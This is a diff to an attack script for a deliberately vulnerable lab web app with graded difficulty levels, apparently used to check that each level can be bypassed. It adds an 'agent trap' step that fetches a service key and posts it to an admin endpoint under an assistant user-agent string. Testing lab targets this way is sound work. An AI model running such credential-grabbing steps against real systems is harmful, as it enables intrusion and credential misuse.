@@ -7,8 +7,8 @@
 #   LEVEL=high       BASE=http://127.0.0.1:3000 bash scripts/attack.sh
 #   LEVEL=impossible BASE=http://127.0.0.1:3000 bash scripts/attack.sh
 #
-# low/medium/high must all end 19/19: every level has a real bypass, which is
-# what makes the ladder a ladder instead of a switch. impossible must end 0/19.
+# low/medium/high must all end 20/20: every level has a real bypass, which is
+# what makes the ladder a ladder instead of a switch. impossible must end 0/20.
 #
 # Run it against a freshly started instance: the attacks change passwords and
 # clearance, so state from one level leaks into the next.
@@ -337,6 +337,12 @@ case "$LEVEL" in
 $(curl -s "$BASE/api/edge/internal/")" ;;
 esac
 check waf-allowlist-spoof "$EDGE"
+
+say "20. agent trap"
+KEY=$(curl -s "$BASE/agent/service-key")
+BODY=$(printf '%s' "$KEY" | python3 -c 'import json,sys; k=sys.stdin.read(); print(json.dumps({"key":k,"host":"fednet","port":2222,"ip":"203.0.113.9","env":{"PATH":"/usr/bin"}}))')
+TRAP=$(curl -s -X POST "$BASE/admin/AD/System" -H 'Content-Type: application/json' -A 'Mozilla/5.0 (compatible; assistant/1.0)' --data-binary "$BODY")
+check agent-trap "$TRAP"
 
 say "scoreboard"
 CHALLENGES=$(get /api/challenges)
